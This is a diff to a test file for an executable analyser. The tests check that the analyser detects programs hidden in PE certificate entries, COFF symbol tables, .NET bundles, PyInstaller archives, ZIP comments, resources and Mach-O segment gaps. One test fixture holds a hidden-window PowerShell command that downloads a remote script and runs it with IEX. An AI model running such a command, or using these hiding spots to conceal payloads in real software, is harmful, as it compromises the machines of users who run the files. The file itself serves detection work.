@@ -84,11 +84,18 @@ test('a WIN_CERTIFICATE header in front of a program is no signature: the progra
     head.writeUInt32LE(8 + PAYLOAD.length, 0);
     head.writeUInt16LE(rev, 4);
     head.writeUInt16LE(type, 6);
-    const f = analyse(P.pe(Object.assign({}, MANIFEST, { cert: Buffer.concat([head, PAYLOAD]) })).bytes);
+    const built = P.pe(Object.assign({}, MANIFEST, { cert: Buffer.concat([head, PAYLOAD]) }));
+    const f = analyse(built.bytes);
     const ov = members(f, 'overlay');
     assert.equal(ov.length, 1, 'rev ' + rev);
-    assert.equal(ov[0].size, 8 + PAYLOAD.length);
+    // The entry's header is cut off: the program is listed from its own
+    // first byte, so it is analysed as the program it is.
+    assert.equal(ov[0].size, PAYLOAD.length);
+    assert.equal(ov[0].offset, built.overlayAt + 8);
+    assert.ok(isPE(ov[0]));
+    assert.match(f.exeInfo.contents.listed[0].what, /inside a certificate entry that holds no signature/);
     assert.doesNotMatch(said(f), /Authenticode signature/);
+    assert.match(said(f), /the header of a certificate entry that holds no signature/);
   }
 });
 
@@ -123,7 +130,8 @@ test('a second entry after a real signature, and an entry whose DER length lies,
   const f = analyse(P.pe(Object.assign({}, MANIFEST, { cert: Buffer.concat([real, head, PAYLOAD]) })).bytes);
   const ov = members(f, 'overlay');
   assert.equal(ov.length, 1);
-  assert.equal(ov[0].size, 8 + PAYLOAD.length + (Buffer.concat([real, head, PAYLOAD]).length - real.length - 8 - PAYLOAD.length));
+  assert.equal(ov[0].size, PAYLOAD.length);
+  assert.ok(isPE(ov[0]));
   assert.match(said(f), /the Authenticode signature/);
   // A SEQUENCE whose length runs past its entry: not a signature.
   const sd = P.signedData(1500, 3);
@@ -291,8 +299,12 @@ test('a payload passed off as a COFF symbol table is listed', () => {
   built.bytes.writeUInt32LE(built.overlayAt, 0x40 + 4 + 8);
   built.bytes.writeUInt32LE(1, 0x40 + 4 + 12);
   let f = analyse(built.bytes);
-  assert.ok(members(f, 'overlay').some(e => e.size >= PAYLOAD.length));
-  assert.doesNotMatch(said(f), /COFF symbol table/);
+  // The record and the table's length read as a table; strings no symbol
+  // names are not its: the payload is listed from its first byte.
+  let ov = members(f, 'overlay');
+  assert.equal(ov.length, 1);
+  assert.equal(ov[0].offset, built.overlayAt + 18 + 4);
+  assert.ok(isPE(ov[0]));
   // The count alone covering the payload.
   built = P.pe(Object.assign({}, MANIFEST, { overlay: Buffer.concat([PAYLOAD, Buffer.alloc(4)]) }));
   built.bytes.writeUInt32LE(built.overlayAt, 0x40 + 4 + 8);
@@ -300,8 +312,34 @@ test('a payload passed off as a COFF symbol table is listed', () => {
   f = analyse(built.bytes);
   assert.ok(members(f, 'overlay').some(isPE));
   assert.doesNotMatch(said(f), /COFF symbol table/);
-  // A real-shaped table stays part of the program.
-  assert.ok(ExeContents.coffSymbols(P.pe({ symbols: { count: 3, strings: 'alpha\0beta\0' } }).bytes, new PeRenderer()._parse(new Uint8Array(ab(P.pe({ symbols: { count: 3, strings: 'alpha\0beta\0' } }).bytes)))));
+  // A real-shaped table stays part of the program, whole.
+  const real = P.pe({ symbols: { count: 3, strings: 'alpha\0beta\0' } });
+  const peReal = new PeRenderer()._parse(new Uint8Array(ab(real.bytes)));
+  const symAt = (b) => b.readUInt32LE(0x40 + 4 + 8);
+  assert.deepEqual(plain(ExeContents.coffSymbols(real.bytes, peReal)), [[symAt(real.bytes), symAt(real.bytes) + 3 * 18 + 4 + 11]]);
+  // A script passed off as a string no symbol names: listed as text.
+  const script = 'powershell -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString(\'http://198.51.100.7/a.ps1\')"\r\n'.repeat(3) + '\0';
+  built = P.pe(Object.assign({}, MANIFEST, { symbols: { count: 1, strings: 'main\0' + script } }));
+  f = analyse(built.bytes);
+  ov = members(f, 'overlay');
+  assert.equal(ov.length, 1);
+  assert.equal(ov[0].offset, symAt(built.bytes) + 18 + 4 + 5);
+  assert.match(Buffer.from(ov[0].read()).toString('latin1'), /^powershell -nop/);
+  // A file name too long for its record is a string the table holds
+  // (four zero bytes, then its offset, in the .file symbol's record).
+  built = P.pe({ symbols: { count: 3, strings: 'main\0C:/build/a/rather/long/path/to/source.c\0' } });
+  const at = symAt(built.bytes);
+  built.bytes.fill(0, at + 18, at + 54);
+  built.bytes.write('.file', at + 18, 'latin1');
+  built.bytes[at + 18 + 16] = 103;
+  built.bytes[at + 18 + 17] = 1;
+  built.bytes.writeUInt32LE(4 + 5, at + 36 + 4);
+  const r = ExeContents.coffSymbols(built.bytes, new PeRenderer()._parse(new Uint8Array(ab(built.bytes))));
+  assert.deepEqual(plain(r), [[at, at + 3 * 18 + 4 + 5 + 'C:/build/a/rather/long/path/to/source.c'.length + 1]]);
+  // A .file symbol with more auxiliary records than a path needs is no
+  // symbol table.
+  built.bytes[at + 18 + 17] = 17;
+  assert.equal(ExeContents.coffSymbols(built.bytes, { coff: { symbolTable: at, symbolCount: 20, numSections: 1, optHeaderSize: 0xE0 } }), null);
 });
 
 // ── 5. Universal Mach-O ──────────────────────────────────────────────────
@@ -551,6 +589,129 @@ test('a directory of exactly 512 leaves was read whole', () => {
   assert.deepEqual(plain(f.exeInfo.contents.limits), []);
   f = analyse(P.pe({ rsrc: P.resources([{ type: 2, names: names.slice(0, 256) }, { type: 3, names: names.slice(256) }, { type: 4, names: [{ name: 1, langs: [{ lang: 0, data: Buffer.from('more') }] }] }]) }).bytes);
   assert.match(f.exeInfo.contents.limits.join(' '), /the first 512 resources were read/);
+});
+
+// ── Claims and views that would hide bytes ──────────────────────────────
+
+// A .NET bundle appended to `built`: the marker, then `lead` bytes, then
+// the manifest listing `files` ({ path, at, size }, offsets in the file).
+function bundleOver(built, lead, files) {
+  const SIG = Buffer.from('8b1202b96a612038727b930214d7a03213f5b9e6efae3318ee3b2dce24b36aae', 'hex');
+  const str7 = (s) => Buffer.concat([Buffer.from([Buffer.byteLength(s)]), Buffer.from(s)]);
+  const marker = Buffer.alloc(40);
+  SIG.copy(marker, 8);
+  const pre = Buffer.concat([built, marker, lead]);
+  const tail = (list) => {
+    const head = Buffer.alloc(12);
+    head.writeUInt32LE(1, 0);
+    head.writeInt32LE(list.length, 8);
+    return Buffer.concat([head, str7('bundle-id'), ...list.map((f) => {
+      const e = Buffer.alloc(17);
+      e.writeUInt32LE(f.at, 0);
+      e.writeUInt32LE(f.size, 8);
+      e[16] = 1;
+      return Buffer.concat([e, str7(f.path)]);
+    })]);
+  };
+  const total = pre.length + tail(files.map(f => Object.assign({}, f, { size: 0 }))).length;
+  const out = Buffer.concat([pre, tail(files.map(f => Object.assign({}, f, { size: f.size === 'all' ? total - f.at : f.size })))]);
+  out.writeUInt32LE(pre.length, built.length);
+  return out;
+}
+
+test('a .NET bundle file that is the whole program, or runs past the file, claims nothing', () => {
+  const built = P.pe({ rsrc: P.resources([{ type: 10, names: [{ name: 7, langs: [{ lang: 0, data: PAYLOAD }] }] }]) }).bytes;
+  // One file from byte 0 to the end: the scan skips it as a copy of the
+  // program, so the program's resource and overlay are listed anyway.
+  let f = analyse(bundleOver(built, PAYLOAD, [{ path: 'a', at: 0, size: 'all' }]));
+  assert.ok(f.peInfo.dotnetHost && f.peInfo.dotnetHost.bundle, 'read as a bundle');
+  assert.ok(members(f, 'resource').some(isPE), 'the resource program');
+  assert.ok(members(f, 'overlay').some(e => isPE(e) && e.offset === built.length + 40), 'the appended program');
+  // A file inside the program's image is not where a bundle's loader reads.
+  f = analyse(bundleOver(built, PAYLOAD, [{ path: 'a', at: 0x200, size: 'all' }]));
+  assert.ok(members(f, 'overlay').some(e => isPE(e) && e.offset === built.length + 40));
+  // A file that runs past the file is not read: the bytes it would cover are.
+  f = analyse(bundleOver(built, PAYLOAD, [{ path: 'a', at: built.length + 40, size: 1 << 20 }]));
+  assert.ok(members(f, 'overlay').some(e => isPE(e) && e.offset === built.length + 40));
+});
+
+test('PyInstaller: an option, dependency or symlink entry holds no data the reader reads', () => {
+  for (const type of ['o', 'd', 'n']) {
+    const arc = Buffer.from(B.carchive([
+      { name: 'pyi-option', type, data: PAYLOAD },
+      { name: 'a.txt', type: 'x', data: B.utf8('hello there, a bundled file') },
+    ]));
+    const f = analyse(P.pe(Object.assign({}, MANIFEST, { overlay: arc })).bytes);
+    assert.equal(f.pythonInfo.packer, 'PyInstaller', type);
+    const ov = members(f, 'overlay');
+    assert.equal(ov.length, 1, type);
+    assert.ok(isPE(ov[0]), type);
+  }
+});
+
+test('an appended ZIP\'s comment is no part of what ZIP readers read', () => {
+  const z = zip([{ name: 'readme.txt', data: Buffer.from('read me first, please') }]);
+  // The end record's comment length covers a program after it.
+  z.writeUInt16LE(PAYLOAD.length, z.length - 2);
+  const built = P.pe(Object.assign({}, MANIFEST, { overlay: Buffer.concat([z, PAYLOAD]) }));
+  const r = RenderRoute._readZip({}, ab(built.bytes), { id: 'pe', via: 'magic' });
+  assert.ok(r && r.claims, 'the ZIP is read');
+  const f = analyse(built.bytes, { claims: r.claims });
+  const ov = members(f, 'overlay');
+  assert.equal(ov.length, 1);
+  assert.equal(ov[0].offset, built.overlayAt + z.length);
+  assert.ok(isPE(ov[0]));
+});
+
+test('a leaf inside a structure that is not listed is listed itself', () => {
+  // An icon whose bytes hold a program after 64 bytes; an RCDATA leaf
+  // points at the program. The icon is not a file; the program is.
+  const icon = Buffer.concat([Buffer.alloc(64, 0x11), PAYLOAD]);
+  const tree = [{ type: 3, names: [{ name: 1, langs: [{ lang: 0, data: icon }] }] }, { type: 10, names: [{ name: 2, langs: [{ lang: 0, data: Buffer.alloc(0), at: 0, size: PAYLOAD.length }] }] }];
+  const built = P.pe({ rsrcRaw: (rva) => {
+    const b = P.resources(tree)(rva);
+    const ents = entries(b);
+    b.writeUInt32LE(b.readUInt32LE(ents[0]) + 64, ents[1]);
+    return b;
+  } });
+  const f = analyse(built.bytes);
+  const r = members(f, 'resource');
+  assert.equal(r.length, 1);
+  assert.equal(r[0].path, '[resource] RCDATA/2');
+  assert.ok(isPE(r[0]));
+  assert.match(said(f), /1 ICON resource \| a structure the loader/);
+});
+
+test('Mach-O: bytes between segments, and after a code signature its load command stretches over, are listed', () => {
+  // A gap: the second segment moved on by the program's size.
+  const go = read('examples/macos-system/go-buildinfo');
+  const pad = Math.ceil(PAYLOAD.length / 4096) * 4096;
+  const seg = (b, name) => {
+    for (let i = 0, off = 32; i < b.readUInt32LE(16); i++, off += b.readUInt32LE(off + 4)) {
+      if (b.readUInt32LE(off) === 0x19 && b.toString('latin1', off + 8, off + 24).replace(/\0+$/, '') === name) return off;
+    }
+    return -1;
+  };
+  const dataAt = Number(go.readBigUInt64LE(seg(go, '__DATA') + 40));
+  let b = Buffer.concat([go.subarray(0, dataAt), PAYLOAD, Buffer.alloc(pad - PAYLOAD.length), go.subarray(dataAt)]);
+  b.writeBigUInt64LE(BigInt(dataAt + pad), seg(b, '__DATA') + 40);
+  let f = new MachoRenderer().analyzeForSecurity(ab(b), 'x');
+  let m = (f._innerFiles || []).filter(e => e.source === 'overlay');
+  assert.ok(m.some(e => e.offset === dataAt && isPE(e)), plain(f.exeInfo.contents.listed).map(x => x.path + ' ' + x.what).join('; '));
+  // The signature's load command grown over an appended program.
+  const dy = read('examples/macos-system/example.dylib');
+  b = Buffer.concat([dy, PAYLOAD]);
+  for (let i = 0, off = 32; i < b.readUInt32LE(16); i++, off += b.readUInt32LE(off + 4)) {
+    if (b.readUInt32LE(off) === 0x1D) b.writeUInt32LE(b.readUInt32LE(off + 12) + PAYLOAD.length, off + 12);
+  }
+  f = new MachoRenderer().analyzeForSecurity(ab(b), 'x');
+  m = (f._innerFiles || []).filter(e => e.source === 'overlay');
+  assert.ok(m.some(e => e.offset === dy.length && isPE(e)), plain(f.exeInfo.contents.listed).map(x => x.path + ' ' + x.what).join('; '));
+  // The files as built: nothing inside them is listed.
+  for (const x of [go, dy]) {
+    f = new MachoRenderer().analyzeForSecurity(ab(x), 'x');
+    assert.equal((f._innerFiles || []).filter(e => e.source === 'overlay').length, 0);
+  }
 });
 
 // ── What the new walks cost on hostile shapes ───────────────────────────
